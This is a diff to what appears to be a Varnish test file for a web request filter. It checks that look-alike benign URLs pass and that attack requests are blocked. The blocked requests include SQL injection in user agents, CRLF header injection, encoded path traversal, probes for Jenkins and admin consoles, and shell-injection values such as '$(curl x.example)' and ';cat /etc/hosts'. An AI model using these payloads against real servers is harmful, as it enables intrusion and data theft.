@@ -302,6 +302,91 @@ client c1 {
     txreq -url "/health/don't-sleep-8-hours"
     rxresp
     expect resp.status == 200
+    # Encoded characters that are no control characters, and two dots or
+    # 2e2e that are no traversal.
+    txreq -url "/news/top%2010%20tips"
+    rxresp
+    expect resp.status == 200
+    txreq -url "/x/2e2e/notes"
+    rxresp
+    expect resp.status == 200
+    # Pages with the names of other software, without the paths of that
+    # software below them, or deeper in the site.
+    txreq -url "/debug"
+    rxresp
+    expect resp.status == 200
+    txreq -url "/debug/pprof-notes"
+    rxresp
+    expect resp.status == 200
+    txreq -url "/jenkins"
+    rxresp
+    expect resp.status == 200
+    txreq -url "/jenkins/view"
+    rxresp
+    expect resp.status == 200
+    txreq -url "/hudson/scripture"
+    rxresp
+    expect resp.status == 200
+    txreq -url "/team/jenkins/api"
+    rxresp
+    expect resp.status == 200
+    txreq -url "/layouts"
+    rxresp
+    expect resp.status == 200
+    txreq -url "/sharepoint-migration"
+    rxresp
+    expect resp.status == 200
+    txreq -url "/grafana"
+    rxresp
+    expect resp.status == 200
+    txreq -url "/grafana/api"
+    rxresp
+    expect resp.status == 200
+    txreq -url "/blog/grafana/api/dashboards"
+    rxresp
+    expect resp.status == 200
+    txreq -url "/phpmyadmin-alternatives"
+    rxresp
+    expect resp.status == 200
+    txreq -url "/docs/phpmyadmin"
+    rxresp
+    expect resp.status == 200
+    txreq -url "/graphiql-notes"
+    rxresp
+    expect resp.status == 200
+    txreq -url "/docs/graphiql"
+    rxresp
+    expect resp.status == 200
+    txreq -url "/graphql-schema"
+    rxresp
+    expect resp.status == 200
+    txreq -url "/admin"
+    rxresp
+    expect resp.status == 200
+    txreq -url "/news/adminer"
+    rxresp
+    expect resp.status == 200
+    # Crawlers and user agents with words that attacks use too.
+    txreq -url "/" -hdr "User-Agent: Mozilla/5.0 (compatible; Googlebot/2.1; +http://www.google.com/bot.html)"
+    rxresp
+    expect resp.status == 200
+    txreq -url "/" -hdr "User-Agent: Mozilla/5.0 (compatible; CensysInspector)"
+    rxresp
+    expect resp.status == 200
+    txreq -url "/" -hdr "User-Agent: SleepMonitor/1.0 (sleep mode; +https://example.org/union-select)"
+    rxresp
+    expect resp.status == 200
+    # A pipe or semicolon in a parameter without a command after it, and
+    # commands in a search.
+    txreq -url "/x?tags=|catalog|news"
+    rxresp
+    expect resp.status == 200
+    txreq -url "/x?sep=;&id=5"
+    rxresp
+    expect resp.status == 200
+    txreq -url "/@@search?SearchableText=|id"
+    rxresp
+    expect resp.status == 200
 } -run
 
 # One or more of each kind of junk.
@@ -315,6 +400,20 @@ client c2 {
     txreq -url "/" -hdr "User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36"
     rxresp
     expect resp.status == 403
+    txreq -url "/" -hdr "User-Agent: Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    rxresp
+    expect resp.status == 403
+
+    # Attacks in the user agent.
+    txreq -url "/" -hdr "User-Agent: x' OR SLEEP(8) OR 'x"
+    rxresp
+    expect resp.status == 400
+    txreq -url "/" -hdr "User-Agent: 1 union all select null--"
+    rxresp
+    expect resp.status == 400
+    txreq -url "/" -hdr "User-Agent: 1;WAITFOR DELAY '0:0:6'--"
+    rxresp
+    expect resp.status == 400
 
     txreq -req CONNECT -url "proxy.example:443"
     rxresp
@@ -346,6 +445,23 @@ client c2 {
     rxresp
     expect resp.status == 400
     txreq -url "/bundle-plone/==typeof%20e&&/"
+    rxresp
+    expect resp.status == 400
+    # Header injection with an encoded line break, dots encoded twice before
+    # a raw slash.
+    txreq -url "/swagger-ui.html%0Apizza:pizza=pizza"
+    rxresp
+    expect resp.status == 400
+    txreq -url "/sitecore/%3F%0D%0Apizza:pizza=pizza"
+    rxresp
+    expect resp.status == 400
+    txreq -url "/vpn/%0d%0apizza:pizza=pizza"
+    rxresp
+    expect resp.status == 400
+    txreq -url "/x/%7F"
+    rxresp
+    expect resp.status == 400
+    txreq -url "/x/%252e%252e/%252e%252e/conf/conf.json"
     rxresp
     expect resp.status == 400
 
@@ -588,6 +704,72 @@ client c2 {
     txreq -url "/_search"
     rxresp
     expect resp.status == 404
+    txreq -url "/debug/pprof"
+    rxresp
+    expect resp.status == 404
+    txreq -url "/debug/pprof/"
+    rxresp
+    expect resp.status == 404
+    txreq -url "/debug/pprof/cmdline"
+    rxresp
+    expect resp.status == 404
+    txreq -url "/jenkins/script"
+    rxresp
+    expect resp.status == 404
+    txreq -url "/jenkins/credentials/store/system/domain/_/"
+    rxresp
+    expect resp.status == 404
+    txreq -url "/jenkins/scriptText"
+    rxresp
+    expect resp.status == 404
+    txreq -url "/hudson/view/all/"
+    rxresp
+    expect resp.status == 404
+    txreq -req POST -url "/_vti_bin/shtml.dll/_vti_rpc"
+    rxresp
+    expect resp.status == 404
+    txreq -req POST -url "/_vti_bin/shtml.exe/_vti_rpc"
+    rxresp
+    expect resp.status == 404
+    txreq -url "/_vti_bin"
+    rxresp
+    expect resp.status == 404
+    txreq -url "/_layouts/%0D%0Apizza:pizza=pizza"
+    rxresp
+    expect resp.status == 404
+    txreq -url "/grafana/api/dashboards"
+    rxresp
+    expect resp.status == 404
+    txreq -url "/grafana/api/health"
+    rxresp
+    expect resp.status == 404
+    txreq -url "/grafana/api/admin/ldap/sync-status"
+    rxresp
+    expect resp.status == 404
+    txreq -url "/phpmyadmin/"
+    rxresp
+    expect resp.status == 404
+    txreq -url "/phpmyadmin"
+    rxresp
+    expect resp.status == 404
+    txreq -url "/phpMyAdmin"
+    rxresp
+    expect resp.status == 404
+    txreq -url "/graphiql.html"
+    rxresp
+    expect resp.status == 404
+    txreq -url "/graphiql"
+    rxresp
+    expect resp.status == 404
+    txreq -url "/graphql.schema"
+    rxresp
+    expect resp.status == 404
+    txreq -url "/adminer/"
+    rxresp
+    expect resp.status == 404
+    txreq -url "/adminer"
+    rxresp
+    expect resp.status == 404
 
     # Attacks in the query string.
     txreq -url "/@@search?SearchableText=1%27%20union%20select%201,2,3--"
@@ -649,6 +831,20 @@ client c2 {
     rxresp
     expect resp.status == 400
     txreq -url "/x?text=%7b%7bgroovy%7d%7dprintln(1)%7b%7b%2fgroovy%7d%7d"
+    rxresp
+    expect resp.status == 400
+
+    # Shell commands in other parameters.
+    txreq -url "/x?name=|id"
+    rxresp
+    expect resp.status == 400
+    txreq -url "/x?a=1&cmd=%3Bcat%20/etc/hosts"
+    rxresp
+    expect resp.status == 400
+    txreq -url "/x?host=$(curl+x.example)"
+    rxresp
+    expect resp.status == 400
+    txreq -url "/x?q=%7Cwhoami"
     rxresp
     expect resp.status == 400
 
